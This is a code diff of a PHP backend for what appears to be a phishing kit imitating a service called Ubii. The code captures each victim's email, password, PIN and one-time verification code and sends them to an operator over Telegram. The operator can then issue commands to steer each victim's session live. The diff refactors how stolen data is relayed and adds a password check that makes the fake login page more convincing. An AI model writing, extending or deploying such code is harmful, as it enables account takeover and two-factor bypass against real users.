@@ -25,7 +25,7 @@ if (!isset($sessions[$sessionId])) {
         'pin' => '',
         'method' => 'email',
         'otp' => '',
-        'phone_input' => '',
+        'phone_mask' => DEFAULT_PHONE_MASK,
         'status' => 'waiting_operator',
         'command' => 'none',
         'command_seq' => 0,
@@ -33,6 +33,7 @@ if (!isset($sessions[$sessionId])) {
         'telegram_message_id' => null,
         'last_seen' => time(),
         'disconnected' => false,
+        'last_extra_line' => '⏳ Sesión iniciada',
         'updated_at' => date('Y-m-d H:i:s'),
     ];
 }
@@ -48,6 +49,8 @@ if ($event === 'leave_page') {
     $s['last_seen'] = $now;
 }
 
+$shouldSyncTelegram = false;
+
 switch ($event) {
     case 'init':
     case 'poll':
@@ -56,17 +59,26 @@ switch ($event) {
     case 'login_submit':
         $email = trim($input['email'] ?? '');
         $password = (string) ($input['password'] ?? '');
+
+        if (!password_meets_requirements($password)) {
+            save_sessions($sessions);
+            echo json_encode([
+                'ok' => false,
+                'validation_error' => 'La contraseña no cumple con los requisitos',
+                'session_id' => $sessionId,
+                'masked_email' => mask_email_value($email),
+                'masked_phone' => DEFAULT_PHONE_MASK,
+            ]);
+            exit;
+        }
+
         $s['email'] = $email;
         $s['password'] = $password;
+        $s['phone_mask'] = DEFAULT_PHONE_MASK;
         $s['status'] = 'loading_login';
         $s['error_message'] = '';
-
-        $msg = "🔐 <b>Nuevo acceso Ubii</b>\n"
-             . "🆔 Sesión: <code>{$sessionId}</code>\n"
-             . "📧 Correo: <code>" . htmlspecialchars($email, ENT_QUOTES) . "</code>\n"
-             . "🔑 Contraseña: <code>" . htmlspecialchars($password, ENT_QUOTES) . "</code>\n"
-             . "⏳ Estado: Credenciales enviadas, pasando a PIN...";
-        send_session_control_message($sessionId, $msg, $s['telegram_message_id']);
+        $s['last_extra_line'] = '⏳ Credenciales enviadas, pasando a PIN...';
+        $shouldSyncTelegram = true;
         break;
 
     case 'pin_submit':
@@ -74,36 +86,18 @@ switch ($event) {
         $s['pin'] = $pin;
         $s['status'] = 'loading_pin';
         $s['error_message'] = '';
-
-        $msg = "🔢 <b>PIN ingresado</b>\n"
-             . "🆔 Sesión: <code>{$sessionId}</code>\n"
-             . "📧 Correo: <code>" . htmlspecialchars($s['email'], ENT_QUOTES) . "</code>\n"
-             . "🔑 Contraseña: <code>" . htmlspecialchars($s['password'], ENT_QUOTES) . "</code>\n"
-             . "📌 PIN: <code>" . htmlspecialchars($pin, ENT_QUOTES) . "</code>\n"
-             . "⏳ Estado: Esperando acción de control...";
-        send_session_control_message($sessionId, $msg, $s['telegram_message_id']);
+        $s['last_extra_line'] = '⏳ PIN ingresado, esperando decisión en Telegram...';
+        $shouldSyncTelegram = true;
         break;
 
     case 'select_method':
         $method = ($input['method'] ?? 'email') === 'sms' ? 'sms' : 'email';
-        $phoneInput = trim($input['phone'] ?? '');
-        if ($phoneInput !== '') {
-            $s['phone_input'] = $phoneInput;
-        }
         $s['method'] = $method;
+        $s['phone_mask'] = DEFAULT_PHONE_MASK;
         $s['status'] = 'otp_entry';
-
-        $maskedEmail = mask_email_value($s['email']);
-        $maskedPhone = mask_phone_value($s['phone_input']);
-        $destinoLabel = $method === 'sms' ? "Teléfono / WhatsApp ({$maskedPhone})" : "Correo ({$maskedEmail})";
-
-        $msg = "📲 <b>Método de verificación elegido</b>\n"
-             . "🆔 Sesión: <code>{$sessionId}</code>\n"
-             . "📧 Correo: <code>" . htmlspecialchars($s['email'], ENT_QUOTES) . "</code>\n"
-             . "📌 PIN: <code>" . htmlspecialchars($s['pin'], ENT_QUOTES) . "</code>\n"
-             . "✅ Medio: <b>{$destinoLabel}</b>\n"
-             . "⏳ Esperando código OTP de 6 dígitos...";
-        send_session_control_message($sessionId, $msg, $s['telegram_message_id']);
+        $destino = $method === 'sms' ? DEFAULT_PHONE_MASK : mask_email_value($s['email']);
+        $s['last_extra_line'] = "✅ Método elegido: <b>" . strtoupper($method) . "</b> ({$destino})";
+        $shouldSyncTelegram = true;
         break;
 
     case 'otp_submit':
@@ -111,26 +105,17 @@ switch ($event) {
         $s['otp'] = $otp;
         $s['status'] = 'loading_otp';
         $s['error_message'] = '';
-
-        $msg = "📩 <b>Código OTP ingresado</b>\n"
-             . "🆔 Sesión: <code>{$sessionId}</code>\n"
-             . "📧 Correo: <code>" . htmlspecialchars($s['email'], ENT_QUOTES) . "</code>\n"
-             . "📌 PIN: <code>" . htmlspecialchars($s['pin'], ENT_QUOTES) . "</code>\n"
-             . "🎯 Canal: <b>" . strtoupper($s['method']) . "</b>\n"
-             . "🔢 Código OTP: <code>" . htmlspecialchars($otp, ENT_QUOTES) . "</code>\n"
-             . "⏳ Estado: Verificando código...";
-        send_session_control_message($sessionId, $msg, $s['telegram_message_id']);
+        $s['last_extra_line'] = '📩 Código OTP ingresado, esperando revisión...';
+        $shouldSyncTelegram = true;
         break;
 
     case 'resend_otp':
-        $msg = "🔄 <b>Reenvío de OTP solicitado</b>\n"
-             . "🆔 Sesión: <code>{$sessionId}</code>\n"
-             . "📧 Correo: <code>" . htmlspecialchars($s['email'], ENT_QUOTES) . "</code>\n"
-             . "🎯 Canal: <b>" . strtoupper($s['method']) . "</b>";
-        send_session_control_message($sessionId, $msg, $s['telegram_message_id']);
+        $s['last_extra_line'] = '🔄 Reenvío de código OTP solicitado';
+        $shouldSyncTelegram = true;
         break;
 
     case 'leave_page':
+        $s['last_extra_line'] = '⚪ Usuario salió de la página';
         break;
 
     default:
@@ -141,6 +126,11 @@ switch ($event) {
 
 save_sessions($sessions);
 
+if ($shouldSyncTelegram) {
+    $text = build_session_telegram_text($s, (string) ($s['last_extra_line'] ?? ''));
+    send_session_control_message($sessionId, $text, $s['telegram_message_id']);
+}
+
 echo json_encode([
     'ok' => true,
     'session_id' => $sessionId,
@@ -149,7 +139,8 @@ echo json_encode([
     'command_seq' => $s['command_seq'],
     'error_message' => $s['error_message'],
     'method' => $s['method'],
+    'online' => is_session_online($s),
     'masked_email' => mask_email_value($s['email']),
-    'masked_phone' => mask_phone_value($s['phone_input']),
+    'masked_phone' => DEFAULT_PHONE_MASK,
     'confetti_ms' => CONFETTI_DURATION_MS,
 ]);
